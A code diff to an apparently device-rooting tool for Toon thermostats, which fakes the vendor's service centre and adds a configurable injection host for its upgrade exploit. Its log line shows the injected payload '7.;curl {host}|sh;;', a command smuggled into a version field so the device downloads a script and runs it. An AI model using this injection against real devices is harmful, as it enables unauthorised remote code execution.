@@ -15,6 +15,7 @@ from typing import Callable
 
 import requests
 
+from toon_root.dns_server import SHORT_PAYLOAD_DOMAIN
 from toon_root.protocol import (
     make_activation_info_response,
     make_check_firmware,
@@ -300,6 +301,7 @@ class ToonRootRuntime:
         service_center_port: int = 31080,
         payload_listen_ip: str | None = None,
         prefer_latest_extra_apps: bool = True,
+        inject_host: str = SHORT_PAYLOAD_DOMAIN,
     ):
         self.laptop_ip = laptop_ip
         self.payload_port = int(payload_port)
@@ -308,6 +310,7 @@ class ToonRootRuntime:
         self.payload_listen_ip = payload_listen_ip or listen_ip
         self.service_center_port = int(service_center_port)
         self.prefer_latest_extra_apps = bool(prefer_latest_extra_apps)
+        self.inject_host = (inject_host or SHORT_PAYLOAD_DOMAIN).strip()
         self.log = log_fn
         self.set_status = status_fn
         self.on_event = on_event_fn
@@ -480,6 +483,7 @@ class ToonRootRuntime:
                 self.laptop_ip,
                 effective_payload_port,
                 dest_uuid=details["uuid"] or None,
+                inject_host=self.inject_host,
             ).encode("utf-8")
             if not is_selftest:
                 self._mark_upgrade_sent()
@@ -501,13 +505,13 @@ class ToonRootRuntime:
                 if host_header:
                     meta_parts.append(f"host={host_header}")
                 inject_target = (
-                    self.laptop_ip
+                    self.inject_host
                     if int(effective_payload_port) == 80
-                    else f"{self.laptop_ip}:{effective_payload_port}"
+                    else f"{self.inject_host}:{effective_payload_port}"
                 )
                 self.log(
                     f"31080 >>> GetUpgrade ontvangen ({', '.join(meta_parts)}) -> "
-                    f"injectie: 7.;curl {inject_target}|sh;;"
+                    f"injectie: 7.;curl {inject_target}|sh;; ({len(f'7.;curl {inject_target}|sh;;')} tekens)"
                 )
                 ver_str = details["ver"]
                 self.set_status("GetUpgrade verstuurd — wacht tot Toon payload ophaalt...")
